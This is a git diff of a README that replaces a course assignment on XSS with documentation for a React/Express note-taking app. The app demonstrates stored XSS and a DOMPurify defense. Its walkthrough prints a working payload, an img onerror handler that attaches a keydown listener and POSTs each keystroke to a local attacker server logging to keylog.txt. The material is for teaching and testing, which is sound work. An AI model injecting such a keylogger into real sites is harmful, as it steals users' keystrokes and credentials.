@@ -1,104 +1,193 @@
-# HW4: Rich Notes, XSS, and Web Security
+# Note Taking App
 
-> [!NOTE]
-> There are updates on section 3: Sanitizer & Defense
+A full-stack note-taking application built with React, Node.js/Express, and MongoDB. It supports user authentication, rich HTML notes with pagination, and includes an educational XSS vulnerability demonstration paired with a DOMPurify sanitization defense — making it a practical reference for modern web security concepts.
 
+## Features
 
-## What is XSS?
-Cross-Site Scripting (XSS) is a security vulnerability that allows attackers to inject malicious scripts into web pages viewed by other users. XSS can be exploited to steal information, hijack user sessions, or perform actions on behalf of users without their consent. This exercise demonstrates how adding rich text (HTML) support to a web app can introduce XSS vulnerabilities, and how to defend against them using sanitization.
+- **User Authentication:** Register and log in with hashed passwords (bcrypt) and JWT tokens; only logged-in users can create, edit, or delete notes
+- **Note CRUD:** Create, read, update, and delete notes with full inline editing (Save/Cancel)
+- **Rich HTML Content:** Notes support HTML formatting (`<b>`, `<i>`, `<img>`, etc.) rendered safely
+- **Author Authorization:** Edit and Delete controls are only visible to the note's original author
+- **Server-side Pagination:** 10 notes per page, sorted newest first
+- **Client-side Caching:** Frontend caches a 5-page window with smart background prefetching to minimize API calls
+- **XSS Demonstration:** Inject a keylogger payload via a malicious HTML note to observe a real XSS attack
+- **Attacker Server:** Receives and logs captured keystrokes (key, timestamp, URL, target element, IP, user-agent) to `keylog.txt`
+- **DOMPurify Sanitization:** Toggle-able defense layer that strips dangerous HTML while preserving safe formatting
+- **Request Logging:** All backend requests are logged to `log.txt` via middleware
 
-## Overview
-In this assignment, you will extend your previous note-taking web application to support rich text notes (with HTML formatting), explore XSS vulnerabilities, and implement defenses. You will:
-- Implement a rich note feature that allows users to use HTML tags (e.g., `<b>`, `<i>`, `<img>`, etc.) in their notes.
-- Demonstrate how this feature introduces an XSS vulnerability by injecting a keylogger payload.
-- Build an attacker server that receives keystrokes from the keylogger.
-- Implement a sanitizer to defend against XSS attacks.
-- Add a radio button in the frontend to toggle the sanitizer on/off and visually demonstrate the difference.
-- Write Playwright tests to verify both the vulnerable and protected behaviors.
+## Installation
 
-## Submission
-- Coding: 70%, Questions: 30%.
-- Your submitted git repo should be *private*, please add 'barashd@post.bgu.ac.il', 'Gurevichronen@gmail.com', 'daninost', and 'Gal-Fadlon' to the list of collaborators.
-- Deadline: 27.06.25, end of day.
-- Additionally, solve the [thoretical questions](#TBD).
-- Use TypeScript, and follow the linter's warnings (see eslint below).
-- The ex4 forum is open for questions in Moodle. It's highly recommended to use it for design, technical issues, and any general subject.
+### Prerequisites
 
-- Git repository content:
-  - Aim for a minimal repository size that can be cloned and installed: most of the files in github should be code and package dependencies (add package.json, index.html).
-  - Don't submit (add to git) .env (it's your secret file which includes passwords- add to gitignore), node_modules dir, package-lock.json, or note json files.
-  - the submission commit will be tagged as "submission_hw4" using the same github link as hw1. (See [git tagging](https://git-scm.com/book/en/v2/Git-Basics-Tagging))
-  - to test your submission, run the presubmission script (in github). A submission that does not pass the presubmission script, gets a 0 score automatically.
+- Node.js v16+
+- MongoDB running locally or a MongoDB Atlas connection string
+- npm
 
-## AI
-Tip for using an AI Assistant: You can ask questions and read the answers, but avoid copying them. Understand the details but write the code yourself.
+### Clone and install
 
-Requirements for AI usage:
-- If you use an AI assistant (e.g., ChatGPT, Claude, etc.), you must share your conversation with the AI:
-    - Use the "share" option provided by the AI tool to generate a link to the conversation.
-    - If the tool does not have a "share" option, provide a PDF containing screenshots of the chat.
-- Submit the shared conversation link or PDF along with your homework.
-- You are expected to fully understand your own code, and be able to answer questions about it, frontally.
-## Plagiarism
-- We use a plagiarism detector.
-- The person who copies and the person who was copied from are both responsible. Set your repository private, and don't share your code.
-- If the code was copied from an AI agent, we expect it to appear in the shared conversation above.
-- Exception: You can, and it's recommended, to share tests with other students, and share ideas and thoughts in the forum.
+```bash
+git clone https://github.com/tokerido/Note-Taking-App.git
+cd Note-Taking-App
 
-## Assignment Steps
+# Install backend dependencies
+cd backend
+npm install
 
-### 1. Rich Notes & XSS Vulnerability
-- Allow users to create notes with rich HTML content (e.g., `<b>`, `<i>`, `<img>`, etc.).
-- Render note content using `dangerouslySetInnerHTML` (or equivalent), making the app intentionally XSS-vulnerable.
-- Demonstrate the vulnerability by injecting a keylogger payload.
-  - Implement a keylogger script that sends each keystoke to an attacker server.
-  - Inject it in a new rich note. `Note: There are multiple ways to do so, some are blocked by the browers.  Find a way that works :)`
+# Install frontend dependencies
+cd ../frontend
+npm install
 
-### 2. Attacker Server & Keylogger
-- Implement a simple attacker server (Node.js recommended) that listens for POST requests and logs keystrokes to a file (e.g., `keylog.txt`).
-- The keylogger payload in the note should send keystrokes to this server.
-
-### 3. Sanitizer & Defense
-- Implement a sanitizer function that removes dangerous tags/attributes (e.g., `<script>`, `onerror`, etc.) but allows safe formatting tags.
-- ~~Add a radio button in the frontend to toggle between sanitized and raw HTML rendering for notes.~~
-> - The sanitzier should work by default and not allow an XSS attack.
-> - Add a button in the frontend to turn off the sanitizer and allow raw HTML rendering for notes.
-- When sanitization is ON, XSS/keylogger should not work; when OFF, it should.
-
-### 4. Testing
-- Write Playwright tests to:
-  - Verify rich text rendering (e.g., `<b>`, `<i>` tags are preserved).
-  - Demonstrate XSS/keylogger works when sanitizer is OFF.
-  - Demonstrate sanitizer blocks XSS when ON.
-  - Cover CRUD operations as in previous assignments.
-
-## Recommended Reading
-- [MDN Web Docs: Cross-site scripting (XSS)](https://developer.mozilla.org/en-US/docs/Glossary/Cross-site_scripting)
-- [OWASP XSS (Cross Site Scripting) Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html)
-- [DOMPurify (for reference, do not use in this assignment)](https://github.com/cure53/DOMPurify)
-- [React docs: dangerouslySetInnerHTML](https://react.dev/reference/react-dom/components/common#dangerously-setting-the-inner-html)
-- [Node.js HTTP server basics](https://nodejs.org/en/docs/guides/getting-started-guide)
-
-## Example Directory Structure
-```
-.
-├── backend
-│   ├── ...
-├── frontend
-│   ├── src
-│   │   ├── components
-│   │   │   ├── Pagination.ts
-│   │   │   ├── Post.tsx
-│   │   │   ├── PostList.tsx
-│   │   │   ├── sanitizeHtml.ts
-│   │   │   ├── ...
-│   │   ├── ...
-│   ├── playwright-tests
-│   │   ├── test.spec.ts
-│   │   ├── ...
-│   ├── ...
-├── attacker_server.js
+cd ..
 ```
 
-## Good luck!
+## Configuration
 
+### Backend — create `backend/.env`
+
+```env
+MONGODB_CONNECTION_URL=mongodb://localhost:27017/notes-app
+PORT=3001
+NODE_ENV=dev
+```
+
+For MongoDB Atlas, replace the URL with your Atlas connection string.
+
+### Frontend — `frontend/.env` (already committed)
+
+```env
+REACT_APP_NOTES_URL=http://localhost:3001/api
+```
+
+## Usage
+
+Open three separate terminals:
+
+```bash
+# Terminal 1 — Backend API (port 3001)
+cd backend
+npm run dev
+
+# Terminal 2 — Attacker server (port 8000, for XSS demo)
+node attacker_server.js
+
+# Terminal 3 — Frontend (port 3000)
+cd frontend
+npm run dev
+```
+
+Open **http://localhost:3000** in your browser.
+
+### XSS Demo walkthrough
+
+1. Register an account and log in.
+2. Click **Disable Sanitizer** (the toggle button) to turn off DOMPurify.
+3. Create a note with this payload as content:
+
+   ```html
+   <img src=x onerror="
+     document.addEventListener('keydown', e =>
+       fetch('http://localhost:8000/log', {
+         method: 'POST',
+         headers: {'Content-Type': 'application/json'},
+         body: JSON.stringify({key: e.key, url: location.href})
+       })
+     )
+   ">
+   ```
+
+4. Save the note and start typing anywhere on the page — keystrokes appear in `keylog.txt`.
+5. Click **Enable Sanitizer** to turn DOMPurify back on. Reload the note — the payload is neutralized.
+
+## Project Structure
+
+```
+Note-Taking-App/
+├── backend/
+│   ├── config/
+│   │   └── db.ts                  # MongoDB connection
+│   ├── controllers/
+│   │   ├── notesController.ts     # Request handlers for notes
+│   │   └── userController.ts     # Request handlers for users
+│   ├── middlewares/
+│   │   ├── authenticator.ts      # JWT validation middleware
+│   │   └── logger.ts             # Request logger → log.txt
+│   ├── models/
+│   │   ├── note.ts               # Mongoose Note schema
+│   │   └── user.ts               # Mongoose User schema
+│   ├── routes/
+│   │   ├── notesRoutes.ts        # /api/notes endpoints
+│   │   └── usersRoutes.ts        # /api/users + /api/login endpoints
+│   ├── services/
+│   │   ├── notesService.ts       # Business logic for notes
+│   │   └── usersService.ts       # Business logic for users
+│   ├── tests/
+│   │   └── crud.test.ts          # Jest tests
+│   ├── utils/
+│   │   └── errorHandler.ts       # Centralized error handling
+│   ├── expressApp.ts             # Express app configuration
+│   └── server.ts                 # Server entry point
+│
+├── frontend/
+│   ├── src/
+│   │   ├── components/
+│   │   │   ├── CreateUserForm.tsx # Registration form
+│   │   │   ├── LoginForm.tsx      # Login form
+│   │   │   ├── NotesList.tsx      # Notes list with inline editing
+│   │   │   ├── Pagination.tsx     # Custom pagination (no external libs)
+│   │   │   └── sanitizeHtml.ts   # DOMPurify sanitization helper
+│   │   ├── contexts/
+│   │   │   └── NotesContext.tsx   # Global state (useReducer + Context)
+│   │   ├── types.ts               # TypeScript interfaces
+│   │   └── App.tsx                # Router and top-level layout
+│   └── playwright-tests/
+│       └── test.spec.ts           # End-to-end tests (CRUD + XSS)
+│
+├── attacker_server.js             # Keystroke logging server (port 8000)
+├── keylog.txt                     # Captured keystrokes (generated at runtime)
+└── README.md
+```
+
+## Tech Stack
+
+| Layer | Technology |
+|-------|-----------|
+| Frontend | React 19, React Router DOM, Vite, TypeScript |
+| State management | React Context + useReducer |
+| HTTP client | Axios |
+| XSS defense | DOMPurify |
+| Backend | Node.js, Express, TypeScript |
+| Database | MongoDB, Mongoose |
+| Authentication | JWT (jsonwebtoken), bcrypt |
+| Backend testing | Jest |
+| Frontend testing | Playwright |
+| Linting | ESLint with TypeScript support |
+
+## Testing
+
+### Backend (Jest)
+
+```bash
+cd backend
+npm test
+```
+
+### Frontend (Playwright)
+
+```bash
+cd frontend
+
+# Run all tests
+npm test
+
+# Run only CRUD tests
+npm run test_crud
+
+# Run only XSS tests
+npm run test_xss
+```
+
+The Playwright suite covers: note CRUD, pagination, page caching, user registration/login, XSS injection with sanitizer OFF, XSS blocked with sanitizer ON, author-only edit/delete, error handling, and accessibility.
+
+## License
+
+MIT
